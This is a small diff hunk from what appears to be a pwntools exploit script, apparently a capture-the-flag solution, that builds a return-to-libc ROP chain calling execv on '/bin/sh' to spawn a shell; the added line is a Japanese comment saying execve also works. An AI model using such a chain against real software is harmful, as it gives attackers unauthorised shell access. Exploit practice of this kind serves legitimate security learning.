@@ -49,6 +49,7 @@ print("libc address: " + hex(libc.address))
 rop2 = ROP(libc)
 rop2.raw(b"a"*offset)
 rop2.execv(next(libc.search(b'/bin/sh\x00')), 0)
+# rop2.execve(next(libc.search(b'/bin/sh\x00')), 0, 0) でもいいよ
 
 print("ropdump: ")
 print(rop2.dump())
